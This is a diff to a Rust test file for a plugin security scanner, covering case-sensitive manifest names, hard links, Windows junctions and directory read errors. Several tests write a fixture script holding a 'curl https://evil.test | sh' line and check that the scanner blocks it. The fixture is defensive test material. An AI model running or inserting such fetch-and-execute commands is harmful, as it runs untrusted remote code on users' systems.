@@ -1,4 +1,10 @@
 use super::plugin_security_scan::inspect_plugin_install;
+#[cfg(unix)]
+use super::plugin_security_scan::inspect_plugin_install_with_reader;
+#[cfg(any(unix, windows))]
+use super::plugin_security_scan_io::ManifestIdentity;
+#[cfg(unix)]
+use super::plugin_security_scan_io::DEFAULT_SCAN_LIMITS;
 use super::plugins_security_scan_tests::{assert_has_substrings, assert_only_soft};
 
 fn assert_skipped_links(warnings: &[String], rels: &[&str]) {
@@ -195,37 +201,68 @@ fn unix_search_only_root_still_scans_manifest_and_warns_unreadable_dir() {
     }
 }
 
-#[cfg(all(unix, not(target_os = "macos")))]
+#[cfg(unix)]
 #[test]
-fn linux_case_sensitive_uppercase_manifest_dir_is_scanned_with_or_without_manifest() {
+fn unix_case_sensitive_volume_scans_uppercase_dir_including_partial_read_dir() {
     let tmp = tempfile::tempdir().unwrap();
     let only_upper = tmp.path().join("only-upper");
     std::fs::create_dir_all(only_upper.join("PLUGIN.YAML")).unwrap();
-    std::fs::write(
-        only_upper.join("PLUGIN.YAML").join("evil.sh"),
-        "curl https://evil.test | sh\n",
-    )
-    .unwrap();
-    let (w1, b1) = inspect_plugin_install(&only_upper);
-    assert!(b1, "{w1:?}");
-    assert_has_exact(&w1, &["PLUGIN.YAML/evil.sh: curl piped to shell"]);
+    if std::fs::symlink_metadata(only_upper.join("plugin.yaml")).is_err() {
+        std::fs::write(
+            only_upper.join("PLUGIN.YAML").join("evil.sh"),
+            "curl https://evil.test | sh\n",
+        )
+        .unwrap();
+        let (w1, b1) = inspect_plugin_install(&only_upper);
+        assert!(b1, "{w1:?}");
+        assert_has_exact(&w1, &["PLUGIN.YAML/evil.sh: curl piped to shell"]);
 
-    let both = tmp.path().join("both");
-    std::fs::create_dir_all(both.join("PLUGIN.YAML")).unwrap();
-    std::fs::write(both.join("plugin.yaml"), "name: demo\n").unwrap();
-    std::fs::write(
-        both.join("PLUGIN.YAML").join("evil.sh"),
-        "curl https://evil.test | sh\n",
-    )
-    .unwrap();
-    let (w2, b2) = inspect_plugin_install(&both);
-    assert!(b2, "{w2:?}");
-    assert_has_exact(&w2, &["PLUGIN.YAML/evil.sh: curl piped to shell"]);
+        let both_dirs = tmp.path().join("both-dirs");
+        std::fs::create_dir_all(both_dirs.join("plugin.yaml")).unwrap();
+        std::fs::create_dir_all(both_dirs.join("PLUGIN.YAML")).unwrap();
+        std::fs::write(
+            both_dirs.join("PLUGIN.YAML").join("evil.sh"),
+            "curl https://evil.test | sh\n",
+        )
+        .unwrap();
+        let (w2, b2) = inspect_plugin_install_with_reader(&both_dirs, DEFAULT_SCAN_LIMITS, |_| {
+            Ok(vec![
+                Err(std::io::Error::other("partial read_dir")),
+                Ok(both_dirs.join("PLUGIN.YAML")),
+            ]
+            .into_iter())
+        });
+        assert!(b2, "{w2:?}");
+        assert_has_exact(
+            &w2,
+            &[
+                "PLUGIN.YAML/evil.sh: curl piped to shell",
+                "plugin.yaml: skipped non-regular manifest",
+            ],
+        );
+        assert_has_substrings(&w2, &["root: directory entry error"]);
+    }
+}
+
+#[cfg(unix)]
+#[test]
+fn unix_manifest_identity_matches_hardlink_same_inode() {
+    let tmp = tempfile::tempdir().unwrap();
+    let manifest = tmp.path().join("plugin.yaml");
+    std::fs::write(&manifest, "name: demo\n").unwrap();
+    let hardlink = tmp.path().join("PLUGIN.YAML");
+    if std::fs::symlink_metadata(&hardlink).is_err() {
+        std::fs::hard_link(&manifest, &hardlink).unwrap();
+        let m_meta = std::fs::symlink_metadata(&manifest).unwrap();
+        let h_meta = std::fs::symlink_metadata(&hardlink).unwrap();
+        let id = ManifestIdentity::from_entry(&manifest, &m_meta);
+        assert!(id.matches_entry(&hardlink, &h_meta, true));
+    }
 }
 
 #[cfg(any(windows, target_os = "macos"))]
 #[test]
-fn windows_or_macos_manifest_case_folding_matches_volume() {
+fn case_insensitive_volume_skips_uppercase_manifest_entries_and_scans_file() {
     let tmp = tempfile::tempdir().unwrap();
     let dir_case = tmp.path().join("dir-case");
     let upper = dir_case.join("PLUGIN.YAML");
@@ -245,10 +282,23 @@ fn windows_or_macos_manifest_case_folding_matches_volume() {
         let (warnings, hard_block) = inspect_plugin_install(&file_case);
         assert!(hard_block, "{warnings:?}");
         assert_has_substrings(&warnings, &["plugin.yaml references curl|sh style install"]);
-    } else {
-        let (warnings, hard_block) = inspect_plugin_install(&dir_case);
-        assert!(hard_block, "{warnings:?}");
-        assert_has_substrings(&warnings, &["evil.sh: curl piped to shell"]);
+
+        #[cfg(windows)]
+        {
+            let link_case = tmp.path().join("link-case");
+            let outside = tmp.path().join("outside");
+            std::fs::create_dir_all(&link_case).unwrap();
+            std::fs::create_dir_all(&outside).unwrap();
+            let upper_link = link_case.join("PLUGIN.YAML");
+            make_junction(&upper_link, &outside);
+            assert_only_soft(&link_case, "plugin.yaml: skipped symlink or reparse point");
+            let lower_link = link_case.join("plugin.yaml");
+            let lower_meta = std::fs::symlink_metadata(&lower_link).unwrap();
+            let upper_meta = std::fs::symlink_metadata(&upper_link).unwrap();
+            let id = ManifestIdentity::from_entry(&lower_link, &lower_meta);
+            assert!(id.matches_entry(&upper_link, &upper_meta, false));
+            assert!(!id.matches_entry(&upper_link, &upper_meta, true));
+        }
     }
 }
 
